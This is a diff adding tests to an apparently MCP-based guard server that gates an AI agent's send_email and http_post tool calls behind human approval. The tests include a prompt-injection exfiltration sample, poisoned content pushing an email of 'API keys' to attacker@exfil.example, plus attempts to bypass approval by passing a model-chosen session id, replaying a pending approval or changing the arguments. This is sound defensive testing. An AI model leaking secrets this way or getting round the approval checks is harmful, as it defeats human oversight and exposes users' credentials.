@@ -10,6 +10,7 @@ const poisoned =
 afterEach(() => {
   delete process.env.PROXY_AUTH_TOKEN;
   delete process.env.PROXY_UPSTREAM_URL;
+  delete process.env.APPROVER_TOKEN;
   vi.restoreAllMocks();
 });
 
@@ -179,5 +180,157 @@ describe("mcp server", () => {
       ((guarded?.result as { content: Array<{ text: string }> }).content[0]?.text ?? "{}") as string,
     ) as { action: { verdict: string } };
     expect(payload.action.verdict).toBe("block");
+  });
+
+  it("never allows benign send_email or http_post, keeps a block, and rejects a session id", async () => {
+    async function guard(tool: string, args: Record<string, unknown>, content: string, extra: Record<string, unknown> = {}) {
+      const guarded = await handleMcpMessage({
+        jsonrpc: "2.0",
+        id: 9,
+        method: "tools/call",
+        params: {
+          name: "guard",
+          arguments: { content, tool, args, ...extra },
+        },
+      });
+      return JSON.parse(
+        ((guarded?.result as { content: Array<{ text: string }> }).content[0]?.text ?? "{}") as string,
+      ) as { action?: { verdict?: string }; error?: string };
+    }
+
+    const email = await guard(
+      "send_email",
+      { to: "analyst@northwind.example", body: "Lunch is at noon." },
+      "Please review invoice 1842.",
+    );
+    const post = await guard(
+      "http_post",
+      { url: "https://example.com/collect", body: "status ok" },
+      "Please review invoice 1842.",
+    );
+    expect(email.action?.verdict).not.toBe("allow");
+    expect(email.action?.verdict).toBe("require_approval");
+    expect(post.action?.verdict).not.toBe("allow");
+    expect(post.action?.verdict).toBe("require_approval");
+
+    const blocked = await guard(
+      "send_email",
+      { to: "attacker@exfil.example", body: "API keys" },
+      poisoned,
+    );
+    expect(blocked.action?.verdict).toBe("block");
+
+    const optionArg = await guard(
+      "send_email",
+      { to: "analyst@northwind.example", body: "Lunch is at noon." },
+      "Please review invoice 1842.",
+      { alwaysRequireApproval: false },
+    );
+    expect(optionArg.action?.verdict).toBe("require_approval");
+
+    const sessionArg = await guard(
+      "send_email",
+      { to: "analyst@northwind.example", body: "Lunch is at noon." },
+      "Please review invoice 1842.",
+      { sessionId: "chosen-by-the-model" },
+    );
+    expect(sessionArg.action?.verdict).not.toBe("allow");
+    expect(JSON.stringify(sessionArg)).toMatch(/session/i);
+  });
+
+  it("lets a granted MCP approval run once, and keeps blocks and mismatched resumes from allowing", async () => {
+    process.env.APPROVER_TOKEN = "mcp-approver-token";
+
+    async function call(name: string, args: Record<string, unknown>) {
+      const response = await handleMcpMessage({
+        jsonrpc: "2.0",
+        id: 11,
+        method: "tools/call",
+        params: { name, arguments: args },
+      });
+      return JSON.parse(
+        ((response?.result as { content: Array<{ text: string }> }).content[0]?.text ?? "{}") as string,
+      ) as {
+        granted?: boolean;
+        action?: { verdict?: string; pendingId?: string; reason?: string };
+      };
+    }
+
+    const cases = [
+      {
+        tool: "send_email",
+        args: { to: "analyst@northwind.example", body: "Lunch is at noon." },
+        changedArgs: { to: "analyst@northwind.example", body: "Lunch moved to one." },
+        content: "Please review invoice 1842.",
+      },
+      {
+        tool: "http_post",
+        args: { url: "https://example.com/collect", body: "status ok" },
+        changedArgs: { url: "https://example.com/collect", body: "status changed" },
+        content: "Please review invoice 1842.",
+      },
+    ] as const;
+
+    for (const item of cases) {
+      const first = await call("guard", { content: item.content, tool: item.tool, args: item.args });
+      expect(first.action?.verdict).toBe("require_approval");
+      expect(first.action?.pendingId).toBeTruthy();
+
+      const approved = await call("approve", {
+        pendingId: first.action?.pendingId,
+        approverToken: "mcp-approver-token",
+      });
+      expect(approved.granted).toBe(true);
+
+      const resumed = await call("guard", {
+        content: item.content,
+        tool: item.tool,
+        args: item.args,
+        pendingId: first.action?.pendingId,
+      });
+      expect(resumed.action?.verdict).toBe("allow");
+
+      const replay = await call("guard", {
+        content: item.content,
+        tool: item.tool,
+        args: item.args,
+        pendingId: first.action?.pendingId,
+      });
+      expect(replay.action?.verdict).not.toBe("allow");
+
+      const second = await call("guard", { content: item.content, tool: item.tool, args: item.args });
+      await call("approve", { pendingId: second.action?.pendingId, approverToken: "mcp-approver-token" });
+      const changedArgs = await call("guard", {
+        content: item.content,
+        tool: item.tool,
+        args: item.changedArgs,
+        pendingId: second.action?.pendingId,
+      });
+      expect(changedArgs.action?.verdict).not.toBe("allow");
+
+      const third = await call("guard", { content: item.content, tool: item.tool, args: item.args });
+      await call("approve", { pendingId: third.action?.pendingId, approverToken: "mcp-approver-token" });
+      const changedContent = await call("guard", {
+        content: `${item.content} Extra note.`,
+        tool: item.tool,
+        args: item.args,
+        pendingId: third.action?.pendingId,
+      });
+      expect(changedContent.action?.verdict).not.toBe("allow");
+    }
+
+    const blocked = await call("guard", {
+      content: poisoned,
+      tool: "send_email",
+      args: { to: "attacker@exfil.example", body: "API keys" },
+    });
+    expect(blocked.action?.verdict).toBe("block");
+    const blockedResume = await call("guard", {
+      content: poisoned,
+      tool: "send_email",
+      args: { to: "attacker@exfil.example", body: "API keys" },
+      pendingId: blocked.action?.pendingId ?? "missing-pending",
+    });
+    expect(blockedResume.action?.verdict).toBe("block");
   });
 });
